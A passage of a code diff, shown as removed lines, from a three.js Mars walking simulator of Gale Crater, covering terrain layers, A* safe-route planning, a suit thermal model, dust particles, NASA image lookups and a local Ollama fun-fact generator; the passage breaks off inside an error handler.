-elevationCtx.putImageData(elevationData,0,0);
-const reliefCanvas=document.createElement('canvas');reliefCanvas.width=reliefCanvas.height=512;
-const reliefCtx=reliefCanvas.getContext('2d');reliefCtx.drawImage(elevationCanvas,0,0,512,512);
-reliefCtx.globalCompositeOperation='multiply';reliefCtx.globalAlpha=.58;reliefCtx.drawImage(hillImg,0,0,512,512);
-const galeDTMLayers=[
- {id:'ortho',name:'HiRISE image',description:'HiRISE ortho image with a Mars tint',image:cv},
- {id:'hillshade',name:'DTM hillshade',description:'Relief shaded from the elevation model',image:hillImg},
- {id:'slope',name:'Slope classes',description:'Green safe slopes through red and black steep terrain',image:slopeImg},
- {id:'elevation',name:'Color elevation',description:'False-color elevation from the DTM grid',image:elevationCanvas},
- {id:'relief',name:'Shaded elevation',description:'DTM elevation colors blended with hillshade',image:reliefCanvas}
-];
-const gripCanvas=document.createElement('canvas');gripCanvas.width=gripCanvas.height=512;
-function drawGripMap(){
- const gc=gripCanvas.getContext('2d'),im=gc.createImageData(gripCanvas.width,gripCanvas.height),d=im.data,step=12;
- for(let y=0;y<gripCanvas.height;y++)for(let x=0;x<gripCanvas.width;x++){
-  const wx=(x+.5)/gripCanvas.width*ext,wz=(y+.5)/gripCanvas.height*ext;
-  const dx=(hAt(wx+step,wz)-hAt(wx-step,wz))/(2*step),dz=(hAt(wx,wz+step)-hAt(wx,wz-step))/(2*step);
-  const use=Math.tan(Math.atan(Math.hypot(dx,dz)))/soilMu,i=(y*gripCanvas.width+x)*4;
-  const color=use<.65?[53,185,111]:use<.85?[229,200,70]:use<1?[239,140,56]:[227,75,75];
-  d[i]=color[0];d[i+1]=color[1];d[i+2]=color[2];d[i+3]=255;
- }
- gc.putImageData(im,0,0);
-}
-drawGripMap();
-const hillTexture=T(hillImg),bumpTexture=new THREE.Texture(hillImg);bumpTexture.needsUpdate=true;bumpTexture.anisotropy=8;
-const mats={lit:new THREE.MeshStandardMaterial({map:surf,bumpMap:bumpTexture,bumpScale:.35,roughness:.98,metalness:0}),haz:new THREE.MeshBasicMaterial({map:T(slopeImg)}),hill:new THREE.MeshBasicMaterial({map:hillTexture}),grip:new THREE.MeshBasicMaterial({map:new THREE.CanvasTexture(gripCanvas)})};
-const R=new THREE.WebGLRenderer({canvas:$('gl'),antialias:true});R.setPixelRatio(Math.min(devicePixelRatio,2));R.shadowMap.enabled=true;R.shadowMap.type=THREE.PCFSoftShadowMap;R.outputEncoding=THREE.sRGBEncoding;R.toneMapping=THREE.ACESFilmicToneMapping;R.toneMappingExposure=1.05;
-const S=new THREE.Scene(),sky=0xd9a273;S.background=new THREE.Color(sky);S.fog=new THREE.Fog(sky,400,3200);
-const cam=new THREE.PerspectiveCamera(70,1,.3,6000);cam.rotation.order='YXZ';
-const sun=new THREE.DirectionalLight(0xfff0dd,1.1),SD=new THREE.Vector3(0,1,0);S.add(sun,sun.target,new THREE.AmbientLight(0xffd9b8,.35),new THREE.HemisphereLight(0xdac6ae,0x51382d,.3));
-sun.castShadow=true;sun.shadow.mapSize.set(4096,4096);Object.assign(sun.shadow.camera,{left:-300,right:300,top:300,bottom:-300,near:1,far:3200});sun.shadow.camera.updateProjectionMatrix();sun.shadow.bias=-.0002;sun.shadow.normalBias=.08;sun.shadow.radius=1.5;
-const skyU={hor:{value:new THREE.Color(.85,.64,.46)},top:{value:new THREE.Color(.5,.4,.36)},sd:{value:new THREE.Vector3(0,1,0)}};
-const mesh=new THREE.Mesh(geo,mats.lit);mesh.castShadow=mesh.receiveShadow=true;S.add(mesh);
-const gridStep=Math.max(3,Math.floor(H/80)),gridRows=[];
-for(let r=0;r<H;r+=gridStep)gridRows.push(r);
-if(gridRows[gridRows.length-1]!==H-1)gridRows.push(H-1);
-const gridPositions=[];
-for(const r of gridRows)for(let c=0;c<H-1;c++){
- const y0=h[r*H+c]-hmin+1.5,y1=h[r*H+c+1]-hmin+1.5;
- gridPositions.push(c*cell,y0,r*cell,(c+1)*cell,y1,r*cell);
-}
-for(let c=0;c<H;c+=gridStep)for(let r=0;r<H-1;r++){
- const y0=h[r*H+c]-hmin+1.5,y1=h[(r+1)*H+c]-hmin+1.5;
- gridPositions.push(c*cell,y0,r*cell,c*cell,y1,(r+1)*cell);
-}
-if((H-1)%gridStep!==0)for(let r=0;r<H-1;r++){
- const c=H-1,y0=h[r*H+c]-hmin+1.5,y1=h[(r+1)*H+c]-hmin+1.5;
- gridPositions.push(c*cell,y0,r*cell,c*cell,y1,(r+1)*cell);
-}
-const gridGeo=new THREE.BufferGeometry();gridGeo.setAttribute('position',new THREE.Float32BufferAttribute(gridPositions,3));
-const gridMaterial=new THREE.ShaderMaterial({
- uniforms:{uColor:{value:new THREE.Color(0x64e5dc)},uOpacity:{value:0},uNearEnd:{value:130},uTime:{value:0}},
- transparent:true,depthWrite:false,
- vertexShader:'varying float vDistance;void main(){vec4 mvPosition=modelViewMatrix*vec4(position,1.);vDistance=length(mvPosition.xyz);gl_Position=projectionMatrix*mvPosition;}',
- fragmentShader:'uniform vec3 uColor;uniform float uOpacity,uNearEnd,uTime;varying float vDistance;void main(){float nearFade=smoothstep(12.,uNearEnd,vDistance);float farFade=1.-smoothstep(5200.,6200.,vDistance);float pulse=.92+.08*sin(uTime*1.5+vDistance*.015);gl_FragColor=vec4(uColor,uOpacity*nearFade*farFade*pulse);}'
-});
-const terrainGrid=new THREE.LineSegments(gridGeo,gridMaterial);terrainGrid.visible=false;terrainGrid.frustumCulled=false;terrainGrid.renderOrder=2;S.add(terrainGrid);
-const skyM=new THREE.Mesh(new THREE.SphereGeometry(5000,24,12),new THREE.ShaderMaterial({uniforms:skyU,side:THREE.BackSide,depthWrite:false,fog:false,
- vertexShader:'varying vec3 v;void main(){v=normalize(position);gl_Position=projectionMatrix*modelViewMatrix*vec4(position,1.);}',
- fragmentShader:'uniform vec3 hor,top,sd;varying vec3 v;void main(){vec3 c=mix(hor,top,smoothstep(0.,.6,v.y));float k=max(dot(normalize(v),normalize(sd)),0.);c+=vec3(.2,.42,.75)*pow(k,18.)*.55*(1.-sd.y)+vec3(1.,.85,.6)*pow(k,220.)*.5;gl_FragColor=vec4(c,1.);}'}));
-skyM.frustumCulled=false;skyM.renderOrder=-2;S.add(skyM);
-const sunDisc=new THREE.Mesh(new THREE.SphereGeometry(90,12,8),new THREE.MeshBasicMaterial({color:0xfff3dc,fog:false}));sunDisc.frustumCulled=false;S.add(sunDisc);
-const beacon=(x,z,col)=>{const m=new THREE.Mesh(new THREE.CylinderGeometry(.18,.28,4,10),new THREE.MeshBasicMaterial({color:col}));m.position.set(x,hAt(x,z)+2,z);m.castShadow=true;S.add(m);return m};
-
-// base: nearest flat ground to the middle of the map
-let hab={x:ext/2,z:ext/2};
-search:for(let rad=0;rad<900;rad+=20)for(let a=0;a<6.3;a+=.5){const x=ext/2+rad*Math.cos(a),z=ext/2+rad*Math.sin(a);
- if(cls(x,z)==0&&cls(x+15,z)==0&&cls(x-15,z)==0&&cls(x,z+15)==0&&cls(x,z-15)==0){hab={x,z};break search}}
-beacon(hab.x,hab.z,0xffb347);
-// science stops: raised ground (ridge crests) on safe ground, 400-1500 m from base
-const cands=[];
-for(let r=12;r<H-12;r+=6)for(let c=12;c<H-12;c+=6){let s=0,k=0;
- for(let a=-10;a<=10;a+=5)for(let b=-10;b<=10;b+=5){s+=h[(r+a)*H+c+b];k++}
- const x=c*cell,z=r*cell,d=Math.hypot(x-hab.x,z-hab.z),pr=h[r*H+c]-s/k;
- if(pr>0&&d>400&&d<1500&&cls(x,z)==0)cands.push({x,z,pr})}
-cands.sort((a,b)=>b.pr-a.pr);
-const stops=[];for(const q of cands){if(stops.every(s=>Math.hypot(s.x-q.x,s.z-q.z)>500))stops.push(q);if(stops.length==4)break}
-stops.forEach(s=>{s.m=beacon(s.x,s.z,0x7ee7ff);s.done=false});
-// scattered rocks: more on rougher ground
-{const N=7000,ro=new THREE.InstancedMesh(new THREE.DodecahedronGeometry(1,0),new THREE.MeshLambertMaterial({color:0xffffff}),N),mt=new THREE.Matrix4(),q=new THREE.Quaternion(),e=new THREE.Euler(),sc3=new THREE.Vector3(),p3=new THREE.Vector3(),col=new THREE.Color();let n=0;
- for(let t=0;t<N*6&&n<N;t++){const x=Math.random()*ext,z=Math.random()*ext,k=cls(x,z);if(k>1||Math.random()>(k?.9:.22)||Math.hypot(x-hab.x,z-hab.z)<25)continue;
-  const r=.15+Math.pow(Math.random(),3)*1.7;e.set(Math.random()*6,Math.random()*6,Math.random()*6);q.setFromEuler(e);sc3.set(r,r*.6,r);p3.set(x,hAt(x,z)+r*.15,z);
-  mt.compose(p3,q,sc3);ro.setMatrixAt(n,mt);const v=.28+Math.random()*.3;col.setRGB(v*1.15,v*.75,v*.55);ro.setColorAt(n,col);n++}
- ro.count=n;ro.instanceMatrix.needsUpdate=true;ro.instanceColor.needsUpdate=true;ro.castShadow=ro.receiveShadow=true;S.add(ro)}
-
-// state
-const P={x:hab.x+20,z:hab.z+20},keys={};let J=0,vy=0,lx=P.x,lz=P.z,ft=0,yaw=0,pitch=0,walked=0,view='fp',D=500,last=P.x+','+P.z,trail=[[P.x,P.z]];
-const WALK=0.7,AIR=8*3600,DOSE_H=0.67/24;
-const suitState={vx:0,vz:0,tempC:27.0,thermalWarning:0,gripWarning:0};
-function terrainSlopeAt(x,z){
- const s=12,dx=(hAt(x+s,z)-hAt(x-s,z))/(2*s),dz=(hAt(x,z+s)-hAt(x,z-s))/(2*s);
- const rise=Math.hypot(dx,dz),angle=Math.atan(rise);
- return {degrees:angle*180/Math.PI,rise,angle,downX:-dx/(rise||1),downZ:-dz/(rise||1)};
-}
-const terrainSlopeDeg=(x,z)=>terrainSlopeAt(x,z).degrees;
-function thermalUpdate(dt){
- const h=Number($('tod').value);
- const solar=(Math.max(0,Math.sin((h-6)*Math.PI/12)));
- const grade=terrainSlopeDeg(P.x,P.z);
- const speed=Math.hypot(suitState.vx,suitState.vz);
- const metabolic=18 + grade*0.9 + speed*7.5;
- const solarHeat=26*solar;
- const cooling=110 + 40*Math.max(0,Math.sin((h-8)*Math.PI/8)) + 20*Math.max(0,1-Math.abs(h-12)/8);
- const net=metabolic + solarHeat - cooling;
- suitState.tempC += (net * dt) / 55;
- suitState.tempC -= 0.08 * dt;
- suitState.tempC=Math.max(22.5,Math.min(34, suitState.tempC));
- if(suitState.tempC>30.5 && !suitState.thermalWarning){
-  suitState.thermalWarning=1;
-  say('PLSS thermal margin is low: slow down, rest, or seek shade.',2500);
- } else if(suitState.tempC<29.5){
-  suitState.thermalWarning=0;
- }
- return {temp:suitState.tempC, load:net, cool:cooling};
-}
-// route planner: A* over the 5 m cost grid (no-go ground is blocked, steep and rough ground costs more)
-const G=gj.w,CM=gj.cell_m,cost=gj.cost,rgp=new THREE.Group();S.add(rgp);
-let path=null,pi=0,auto=false,routePoints=[],routeDistances=[],routeTargets=[],routeTargetIndex=0,routeProgressDistance=0,routeProgressSegment=0,routeLength=0,routeLabel='',routeGlow=null,routeCore=null,routeArrow=null,gridFade=0,gridTarget=0;
-const cellOf=(x,z)=>Math.min(G-1,Math.max(0,z/CM|0))*G+Math.min(G-1,Math.max(0,x/CM|0));
-function astar(sx,sz,tx,tz){const s0=cellOf(sx,sz),t=cellOf(tx,tz),tr=t/G|0,tc=t%G,g=new Float32Array(G*G).fill(1e9),from=new Int32Array(G*G).fill(-1),cl=new Uint8Array(G*G),hp=[];
- const push=(f,i)=>{hp.push([f,i]);let k=hp.length-1;while(k>0){const q=(k-1)>>1;if(hp[q][0]<=hp[k][0])break;[hp[q],hp[k]]=[hp[k],hp[q]];k=q}};
- const pop=()=>{const top=hp[0],last=hp.pop();if(hp.length){hp[0]=last;let k=0;for(;;){const l=2*k+1,r=l+1;let m=k;if(l<hp.length&&hp[l][0]<hp[m][0])m=l;if(r<hp.length&&hp[r][0]<hp[m][0])m=r;if(m==k)break;[hp[m],hp[k]]=[hp[k],hp[m]];k=m}}return top};
- g[s0]=0;push(0,s0);
- while(hp.length){const i=pop()[1];if(cl[i])continue;cl[i]=1;if(i==t)break;const r=i/G|0,c=i%G;
-  for(let dr=-1;dr<=1;dr++)for(let dc=-1;dc<=1;dc++){if(!dr&&!dc)continue;const rr=r+dr,cc=c+dc;if(rr<0||cc<0||rr>=G||cc>=G)continue;const j=rr*G+cc;if(cl[j]||cost[j]>=9000)continue;
-   const ng=g[i]+(cost[i]+cost[j])/2*(dr&&dc?1.414:1);if(ng<g[j]){g[j]=ng;from[j]=i;const a=Math.abs(rr-tr),b=Math.abs(cc-tc);push(ng+Math.max(a,b)+.414*Math.min(a,b),j)}}}
- if(from[t]<0&&s0!=t)return null;const out=[];for(let i=t;i!=-1;i=from[i])out.push([(i%G+.5)*CM,((i/G|0)+.5)*CM]);return out.reverse()}
-function clearRoute(){
- while(rgp.children.length){const object=rgp.children[0];rgp.remove(object);if(object.geometry)object.geometry.dispose();if(object.material)object.material.dispose()}
- routePoints=[];routeDistances=[];routeTargets=[];routeTargetIndex=0;routeProgressDistance=0;routeProgressSegment=0;routeLength=0;routeLabel='';routeGlow=routeCore=routeArrow=null;
- $('routeMetrics').classList.remove('active');
-}
-function updateRouteProgress(){
- if(routePoints.length<2)return;
- let closest=Infinity,bestDistance=routeProgressDistance,bestSegment=routeProgressSegment;
- for(let i=Math.max(0,routeProgressSegment-1);i<routePoints.length-1;i++){
-  const a=routePoints[i],b=routePoints[i+1],dx=b.x-a.x,dz=b.z-a.z,length2=dx*dx+dz*dz;
-  const t=length2?Math.max(0,Math.min(1,((P.x-a.x)*dx+(P.z-a.z)*dz)/length2)):0;
-  const x=a.x+dx*t,z=a.z+dz*t,d2=(P.x-x)*(P.x-x)+(P.z-z)*(P.z-z);
-  if(d2<closest){closest=d2;bestDistance=routeDistances[i]+t*(routeDistances[i+1]-routeDistances[i]);bestSegment=i}
- }
- if(closest<60*60){routeProgressDistance=Math.max(routeProgressDistance,bestDistance);routeProgressSegment=bestSegment}
-}
-function formatRouteDistance(distance){return distance>=1000?(distance/1000).toFixed(2)+' km':Math.round(distance)+' m'}
-function formatRouteEta(seconds){
- if(seconds<=0)return 'Arrived';
- const totalSeconds=Math.ceil(seconds);
- if(totalSeconds<60)return totalSeconds+' sec';
- const minutes=Math.ceil(totalSeconds/60);
- return minutes>=60?Math.floor(minutes/60)+' h '+String(minutes%60).padStart(2,'0')+' min':minutes+' min';
-}
-function updateRouteArrow(){
- if(!routeArrow)return;
- while(routeTargetIndex<routeTargets.length){
-  const index=routeTargets[routeTargetIndex],target=routePoints[index];
-  if(Math.hypot(P.x-target.x,P.z-target.z)<=4||routeProgressDistance>=routeDistances[index])routeTargetIndex++;
-  else break;
- }
- if(routeTargetIndex>=routeTargets.length){routeArrow.visible=false;return}
- const index=routeTargets[routeTargetIndex],target=routePoints[index];
- let tangent=index+1;
- while(tangent<routePoints.length-1&&routeDistances[tangent]-routeDistances[index]<20)tangent++;
- if(index===routePoints.length-1)tangent=index-1;
- const next=routePoints[tangent],dx=index===routePoints.length-1?target.x-next.x:next.x-target.x,dz=index===routePoints.length-1?target.z-next.z:next.z-target.z,length=Math.hypot(dx,dz)||1;
- const forwardX=dx/length,forwardZ=dz/length,sideX=forwardZ,sideZ=-forwardX;
- const shape=[[-.8,-2.5],[.8,-2.5],[.8,.4],[2.4,.4],[0,3.8],[-2.4,.4],[-.8,.4]];
- const positions=routeArrow.geometry.getAttribute('position');
- shape.forEach((point,i)=>{
-  const x=target.x+sideX*point[0]+forwardX*point[1],z=target.z+sideZ*point[0]+forwardZ*point[1];
-  positions.setXYZ(i,x,hAt(x,z)+.55,z);
- });
- positions.needsUpdate=true;routeArrow.geometry.computeVertexNormals();routeArrow.geometry.computeBoundingSphere();
- routeArrow.visible=true;
-}
-function updateRouteReadout(){
- if(!path){$('routeMetrics').classList.remove('active');return}
- updateRouteProgress();updateRouteArrow();
- const remaining=Math.max(0,routeLength-routeProgressDistance);
- const speed=auto?16:Math.max(WALK,Math.hypot(suitState.vx,suitState.vz));
- const eta=formatRouteEta(remaining/speed);
- $('routeTotal').textContent=formatRouteDistance(routeLength);
- $('routeRemaining').textContent=formatRouteDistance(remaining);
- $('routeEta').textContent=eta;$('routeMetrics').classList.add('active');
- $('rinfo').textContent=routeLabel+' · Total '+formatRouteDistance(routeLength)+' · Remaining '+formatRouteDistance(remaining)+' · ETA '+eta;
-}
-function showPath(p,label){
- clearRoute();path=p;pi=0;let len=0;
- routeLabel=label;
- for(let i=0;i<p.length;i++){
-  const [x,z]=p[i];routePoints.push(new THREE.Vector3(x,hAt(x,z)+.9,z));
-  if(i)len+=routePoints[i].distanceTo(routePoints[i-1]);
-  routeDistances.push(len);
- }
- routeLength=len;
- if(routePoints.length>1){
-  const glowGeo=new THREE.BufferGeometry().setFromPoints(routePoints),coreGeo=new THREE.BufferGeometry().setFromPoints(routePoints);
-  routeGlow=new THREE.Line(glowGeo,new THREE.LineBasicMaterial({color:0x00d9ff,transparent:true,opacity:.32,depthWrite:false}));
-  routeCore=new THREE.Line(coreGeo,new THREE.LineBasicMaterial({color:0x9bfff2,transparent:true,opacity:.88,depthWrite:false}));
-  routeGlow.renderOrder=routeCore.renderOrder=3;rgp.add(routeGlow,routeCore);
-  for(let i=1,next=40;i<routePoints.length;i++)while(routeDistances[i]>=next){routeTargets.push(i);next+=40}
-  if(routeTargets[routeTargets.length-1]!==routePoints.length-1)routeTargets.push(routePoints.length-1);
-  const arrowGeo=new THREE.BufferGeometry();arrowGeo.setAttribute('position',new THREE.Float32BufferAttribute(new Float32Array(21),3));
-  arrowGeo.setIndex([0,1,2,0,2,6,2,3,4,2,4,6,4,5,6]);
-  arrowGeo.computeVertexNormals();
-  routeArrow=new THREE.Mesh(arrowGeo,new THREE.MeshBasicMaterial({color:0x58ffe3,transparent:true,opacity:.92,side:THREE.DoubleSide,depthWrite:false}));
-  routeArrow.renderOrder=4;rgp.add(routeArrow);
- }
- updateRouteReadout();return true;
-}
-function plan(tx,tz,label){const p=astar(P.x,P.z,tx,tz);if(!p){path=null;clearRoute();$('rinfo').textContent='No safe route found.';return false}return showPath(p,label)}
-function optimizeTour(){
- const remaining=stops.filter(s=>!s.done),combined=[],order=[],unreachable=[];let x=P.x,z=P.z;
- while(remaining.length){
-  let best=-1,bestPath=null,bestLength=Infinity;
-  for(let i=0;i<remaining.length;i++){
-   const candidate=astar(x,z,remaining[i].x,remaining[i].z);if(!candidate)continue;
-   let length=0;for(let j=1;j<candidate.length;j++)length+=Math.hypot(candidate[j][0]-candidate[j-1][0],candidate[j][1]-candidate[j-1][1]);
-   if(length<bestLength){best=i;bestPath=candidate;bestLength=length}
-  }
-  if(best<0){unreachable.push(...remaining.map(s=>stops.indexOf(s)+1));remaining.length=0;break}
-  const stop=remaining.splice(best,1)[0];order.push(stops.indexOf(stop)+1);
-  combined.push(...(combined.length?bestPath.slice(1):bestPath));x=stop.x;z=stop.z;
- }
- const back=astar(x,z,hab.x,hab.z);if(!back){say('Tour optimization failed: no safe return route to base.',4000);return false}
- combined.push(...(combined.length?back.slice(1):back));
- auto=false;showPath(combined,'Optimized safe tour (greedy A* legs), stops '+(order.join(' → ')||'none')+' → base'+(unreachable.length?'; skipped unreachable stop(s): '+unreachable.join(', '):''));return true;
-}
-const nextStop=()=>stops.filter(s=>!s.done).sort((a,b)=>Math.hypot(a.x-P.x,a.z-P.z)-Math.hypot(b.x-P.x,b.z-P.z))[0];
-const doPlan=()=>{const s=nextStop();return s?plan(s.x,s.z,'Route to stop '+(stops.indexOf(s)+1)):plan(hab.x,hab.z,'Route to base')};
-const doFollow=()=>{if(path||doPlan())auto=true};
-const doAbort=()=>{if(plan(hab.x,hab.z,'ABORT route to base')){auto=true;say('ABORT: following the safest route back to base.',3500)}};
-$('bR').onclick=doPlan;$('bF').onclick=doFollow;$('bB').onclick=doAbort;
-// dust: wind-blown motes near you, plus puffs from footsteps and landings that fall under Mars gravity with drag
-const NP=1800,AMB=1200,pp=new Float32Array(NP*3),pv=new Float32Array(NP*3),pa=new Float32Array(NP),pl=new Float32Array(NP),ps=new Float32Array(NP),pgm=new THREE.BufferGeometry();
-pgm.setAttribute('position',new THREE.BufferAttribute(pp,3));pgm.setAttribute('alpha',new THREE.BufferAttribute(pa,1));pgm.setAttribute('size',new THREE.BufferAttribute(ps,1));
-const pts=new THREE.Points(pgm,new THREE.ShaderMaterial({transparent:true,depthWrite:false,uniforms:{col:{value:new THREE.Color(.78,.55,.38)},px:{value:innerHeight*Math.min(devicePixelRatio,2)/1.4}},
- vertexShader:'attribute float alpha;attribute float size;varying float a;uniform float px;void main(){a=alpha;vec4 m=modelViewMatrix*vec4(position,1.);gl_PointSize=size*px/(-m.z);gl_Position=projectionMatrix*m;}',
- fragmentShader:'uniform vec3 col;varying float a;void main(){float d=length(gl_PointCoord-.5)*2.;gl_FragColor=vec4(col,a*smoothstep(1.,.2,d));}'}));pts.frustumCulled=false;S.add(pts);
-let pn=0;for(let i=0;i<AMB;i++){pp[i*3]=P.x+(Math.random()-.5)*120;pp[i*3+1]=hAt(P.x,P.z)+Math.random()*25;pp[i*3+2]=P.z+(Math.random()-.5)*120;ps[i]=.25+Math.random()*.5;pa[i]=.12}
-function puff(x,y,z,n){for(let k=0;k<n;k++){const i=AMB+(pn++)%(NP-AMB);pp[i*3]=x+Math.random()-.5;pp[i*3+1]=y+.1;pp[i*3+2]=z+Math.random()-.5;
- pv[i*3]=(Math.random()-.5)*1.6;pv[i*3+1]=.6+Math.random()*1.6;pv[i*3+2]=(Math.random()-.5)*1.6;pl[i]=1+Math.random()*1.5;ps[i]=.6+Math.random()*.9}}
-function stepParticles(dt){const wx=2.2,wz=.8,tt=performance.now()/900;
- for(let i=0;i<AMB;i++){pp[i*3]+=wx*dt;pp[i*3+2]+=wz*dt+Math.sin(tt+i)*.15*dt;
-  if(Math.abs(pp[i*3]-P.x)>60)pp[i*3]=P.x-Math.sign(pp[i*3]-P.x)*59;if(Math.abs(pp[i*3+2]-P.z)>60)pp[i*3+2]=P.z-Math.sign(pp[i*3+2]-P.z)*59;
-  const g=hAt(pp[i*3],pp[i*3+2]);if(pp[i*3+1]<g+.3||pp[i*3+1]>g+30)pp[i*3+1]=g+.5+Math.random()*20}
- for(let i=AMB;i<NP;i++){if(pl[i]<=0){pa[i]=0;continue}pl[i]-=dt;pv[i*3+1]-=3.71*dt*.35;const dr=Math.exp(-1.6*dt);pv[i*3]=pv[i*3]*dr+wx*dt*.5;pv[i*3+1]*=dr;pv[i*3+2]*=dr;
-  pp[i*3]+=pv[i*3]*dt;pp[i*3+1]+=pv[i*3+1]*dt;pp[i*3+2]+=pv[i*3+2]*dt;pa[i]=Math.max(0,Math.min(.55,pl[i]*.5))}
- pgm.attributes.position.needsUpdate=pgm.attributes.alpha.needsUpdate=pgm.attributes.size.needsUpdate=true}
-// full map: pan, zoom, search, click a spot to plan a safe route there
-const MV=$('mapview'),bc=$('big'),bx=bc.getContext('2d');let mv={x:ext/2,z:ext/2,s:.3},pin=null,mlay=0,mopen=false,dg=null;
-const livePeers=new Map(),shareId=Math.random().toString(36).slice(2),liveChannel=typeof BroadcastChannel==='undefined'?null:new BroadcastChannel('marswalk-gale-live-v1');
-let liveSharing=false,shareTimer=null;
-const toLL=(x,z)=>[mj.lat_top+(mj.lat_bottom-mj.lat_top)*z/ext,mj.lon_left+(mj.lon_right-mj.lon_left)*x/ext];
-const nasaSearchCache=new Map(),MARS_RADIUS=3396190;
-let locationRequest=0,selectedLocation=null,activeFactController=null;
-function closestRoverPoint(lat,lon){
- let best=null,bestDistance=Infinity;
- roverPoints.forEach(point=>{
-  const toRad=Math.PI/180,dLat=(point.lat-lat)*toRad,dLon=(point.lon-lon)*toRad;
-  const a=Math.sin(dLat/2)**2+Math.cos(lat*toRad)*Math.cos(point.lat*toRad)*Math.sin(dLon/2)**2;
-  const distance=2*MARS_RADIUS*Math.atan2(Math.sqrt(a),Math.sqrt(1-a));
-  if(distance<bestDistance){best=point;bestDistance=distance}
- });
- return best?{point:best,distance:bestDistance}:null;
-}
-function imageSol(item){
- const text=[item.data&&item.data[0]&&item.data[0].description,item.data&&item.data[0]&&item.data[0].title].filter(Boolean).join(' ');
- const matches=[...text.matchAll(/\b(\d{1,3}(?:,\d{3})?|\d{1,5})(?:st|nd|rd|th)?\s+(?:Martian\s+day,\s+or\s+sol|sol)\b/gi)];
- return matches.length?Number(matches[0][1].replace(/,/g,'')):null;
-}
-function nasaImagesForSol(sol){
- const approximateDate=new Date(Date.UTC(2012,7,6)+Math.max(0,sol-1)*88775*1000);
- const targetYear=approximateDate.getUTCFullYear(),currentYear=new Date().getUTCFullYear();
- const yearStart=Math.max(2012,targetYear-2),yearEnd=Math.max(yearStart,Math.min(currentYear,targetYear+1));
- const cacheKey=yearStart+'-'+yearEnd;
- if(!nasaSearchCache.has(cacheKey)){
-  const query=new URLSearchParams({q:'Curiosity rover Mount Sharp Gale Crater',media_type:'image',year_start:String(yearStart),year_end:String(yearEnd),page_size:'100'});
-  const controller=new AbortController(),timeout=setTimeout(()=>controller.abort(),15000);
-  const request=fetch('https://images-api.nasa.gov/search?'+query.toString(),{signal:controller.signal})
-   .then(response=>{if(!response.ok)throw new Error('NASA Images API returned HTTP '+response.status);return response.json()})
-   .then(data=>{
-    const items=data.collection&&data.collection.items||[];
-    if(!items.length)throw new Error('NASA returned no Curiosity image results for this time period.');
-    return items;
-   }).finally(()=>clearTimeout(timeout));
-  nasaSearchCache.set(cacheKey,request);
- }
- return nasaSearchCache.get(cacheKey).then(items=>items.map(item=>({item,sol:imageSol(item)}))
-  .sort((a,b)=>{
-   const aHasSol=Number.isFinite(a.sol),bHasSol=Number.isFinite(b.sol);
-   if(aHasSol&&bHasSol)return Math.abs(a.sol-sol)-Math.abs(b.sol-sol);
-   if(aHasSol!==bHasSol)return aHasSol?-1:1;
-   const target=approximateDate.getTime(),aDate=Date.parse(a.item.data&&a.item.data[0]&&a.item.data[0].date_created)||0,bDate=Date.parse(b.item.data&&b.item.data[0]&&b.item.data[0].date_created)||0;
-   return Math.abs(aDate-target)-Math.abs(bDate-target);
-  })[0].item);
-}
-function drawPinCrop(lat,lon){
- if(!orthoImg||lat>mj.lat_top||lat<mj.lat_bottom||lon<mj.lon_left||lon>mj.lon_right){$('tileFigure').style.display='none';return false}
- const width=orthoImg.naturalWidth||orthoImg.width,height=orthoImg.naturalHeight||orthoImg.height;
- const centerX=(lon-mj.lon_left)/(mj.lon_right-mj.lon_left)*width,centerY=(mj.lat_top-lat)/(mj.lat_top-mj.lat_bottom)*height;
- const cropWidth=width*.14,cropHeight=height*.14,sourceX=Math.max(0,Math.min(width-cropWidth,centerX-cropWidth/2)),sourceY=Math.max(0,Math.min(height-cropHeight,centerY-cropHeight/2));
- const crop=document.createElement('canvas');crop.width=320;crop.height=180;
- crop.getContext('2d').drawImage(orthoImg,sourceX,sourceY,cropWidth,cropHeight,0,0,crop.width,crop.height);
- $('tilePhoto').src=crop.toDataURL('image/jpeg',.84);$('tilePhoto').style.display='block';$('tileFigure').style.display='block';
- $('tileCaption').textContent='Static crop of the bundled HiRISE orthorectified image, centered on this pin.';
- return true;
-}
-function generateFunFact(requestId){
- const context=selectedLocation;
- if(!context||context.requestId!==requestId)return;
- const model=$('ollamaModel').value.trim();
- if(!model){$('ollamaStatus').textContent='Enter the name of an Ollama model installed on this computer.';return}
- $('locFact').textContent='Generating a NASA-grounded fact…';$('ollamaStatus').textContent='Connecting to local Ollama…';
- const source=context.photo&&context.photo.data&&context.photo.data[0];
- const nasaContext=source&&source.description?source.description:
-  'NASA describes Gale Crater as Curiosity’s landing site. The crater contains Mount Sharp, a layered mountain about 5 kilometers tall; studying its layers helps scientists learn how Mars changed over time.';
- const prompt='Write exactly one concise, interesting Mars fun fact (one or two sentences) using only the NASA source text below. Do not invent details, and do not claim the source image shows the selected pin. If the source is about a different location, make the fact clearly about Gale Crater or Curiosity in general. Coordinates: '+context.lat.toFixed(5)+'° latitude, '+context.lon.toFixed(5)+'° longitude. Nearest recorded Curiosity waypoint: Sol '+context.nearest.point.sol+', about '+(context.nearest.distance/1000).toFixed(1)+' km away. NASA source text: '+nasaContext;
- if(activeFactController)activeFactController.abort();
- const controller=new AbortController(),timeout=setTimeout(()=>controller.abort(),120000);
- activeFactController=controller;
- let answer='';
- fetch('http://localhost:11434/api/generate',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({model:model,prompt:prompt,stream:true,options:{temperature:.3,num_predict:120}}),signal:controller.signal})
-  .then(response=>{
-   if(!response.ok)throw new Error('Ollama returned HTTP '+response.status);
-   if(!response.body||!response.body.getReader)throw new Error('This browser does not support Ollama streaming.');
-   const reader=response.body.getReader(),decoder=new TextDecoder();
-   let buffer='';
-   const readLine=line=>{
-    if(!line.trim())return;
-    const data=JSON.parse(line);
-    if(data.error)throw new Error(data.error);
-    if(typeof data.response==='string'){
-     answer+=data.response;
-     if(locationRequest===requestId&&activeFactController===controller){
-      $('locFact').textContent=answer.trimStart();
-      $('ollamaStatus').textContent='Receiving the NASA-grounded response from '+model+'…';
-     }
-    }
-   };
-   const readNext=()=>reader.read().then(result=>{
-    buffer+=decoder.decode(result.value||new Uint8Array(),{stream:!result.done});
-    const lines=buffer.split(/\r?\n/);buffer=lines.pop();
-    lines.forEach(readLine);
-    if(result.done){if(buffer.trim())readLine(buffer);return answer}
-    return readNext();
-   });
-   return readNext();
-  })
-  .then(()=>{
-   if(locationRequest!==requestId||activeFactController!==controller)return;
-   if(!answer.trim())throw new Error('Ollama returned an empty fact.');
-   $('locFact').textContent=answer.trim();$('ollamaStatus').textContent='Generated locally with '+model+'.';
-  })
-  .catch(error=>{
